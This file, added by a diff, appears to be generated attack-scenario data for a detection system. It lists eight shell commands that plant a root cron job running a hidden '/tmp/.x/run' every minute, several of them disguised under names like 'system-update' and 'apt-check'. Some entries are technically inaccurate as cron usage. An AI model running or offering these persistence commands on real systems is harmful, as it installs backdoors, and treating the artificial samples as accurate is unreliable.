@@ -1,0 +1,108 @@
+{
+  "category": "attack:A02_cron_persistence",
+  "kind": "attack",
+  "profile": null,
+  "scenario": "A02_cron_persistence",
+  "description": "persist by writing a cron job",
+  "model": "huihui_ai/qwen2.5-coder-abliterate:7b",
+  "prompt_version": 1,
+  "generated_at": "2026-12-31T18:07:41Z",
+  "entries": [
+    {
+      "role": "write",
+      "exe": "/bin/bash",
+      "cmdline": "echo '* * * * * root /tmp/.x/run' > /etc/cron.d/backdoor",
+      "path": "/etc/cron.d/backdoor",
+      "op": "create",
+      "tags": [
+        "cron",
+        "persistence",
+        "root"
+      ]
+    },
+    {
+      "role": "write",
+      "exe": "/bin/bash",
+      "cmdline": "printf '* * * * * root /tmp/.x/run ' | tee -a /etc/cron.d/system-update",
+      "path": "/etc/cron.d/system-update",
+      "op": "modify",
+      "tags": [
+        "cron",
+        "persistence",
+        "system"
+      ]
+    },
+    {
+      "role": "write",
+      "exe": "/bin/bash",
+      "cmdline": "crontab -l > /tmp/root_cron && echo '* * * * * root /tmp/.x/run' >> /tmp/root_cron && crontab /tmp/root_cron",
+      "path": "/var/spool/cron/crontabs/root",
+      "op": "modify",
+      "tags": [
+        "cron",
+        "persistence",
+        "root"
+      ]
+    },
+    {
+      "role": "write",
+      "exe": "/bin/sh",
+      "cmdline": "echo '* * * * * root /tmp/.x/run' > /etc/cron.daily/apt-check",
+      "path": "/etc/cron.daily/apt-check",
+      "op": "create",
+      "tags": [
+        "cron",
+        "persistence",
+        "daily"
+      ]
+    },
+    {
+      "role": "write",
+      "exe": "/usr/bin/crontab",
+      "cmdline": "/usr/bin/crontab -e > /var/spool/cron/crontabs/root && echo '* * * * * root /tmp/.x/run' >> /var/spool/cron/crontabs/root",
+      "path": "/var/spool/cron/crontabs/root",
+      "op": "modify",
+      "tags": [
+        "cron",
+        "persistence",
+        "root"
+      ]
+    },
+    {
+      "role": "write",
+      "exe": "/bin/bash",
+      "cmdline": "echo '* * * * * root /tmp/.x/run' | tee -a /etc/cron.d/cleanup",
+      "path": "/etc/cron.d/cleanup",
+      "op": "modify",
+      "tags": [
+        "cron",
+        "persistence",
+        "cleanup"
+      ]
+    },
+    {
+      "role": "write",
+      "exe": "/bin/sh",
+      "cmdline": "echo '* * * * * root /tmp/.x/run' > /etc/cron.hourly/backup",
+      "path": "/etc/cron.hourly/backup",
+      "op": "create",
+      "tags": [
+        "cron",
+        "persistence",
+        "hourly"
+      ]
+    },
+    {
+      "role": "write",
+      "exe": "/bin/bash",
+      "cmdline": "echo '* * * * * root /tmp/.x/run' | tee -a /etc/cron.weekly/update",
+      "path": "/etc/cron.weekly/update",
+      "op": "modify",
+      "tags": [
+        "cron",
+        "persistence",
+        "weekly"
+      ]
+    }
+  ]
+}
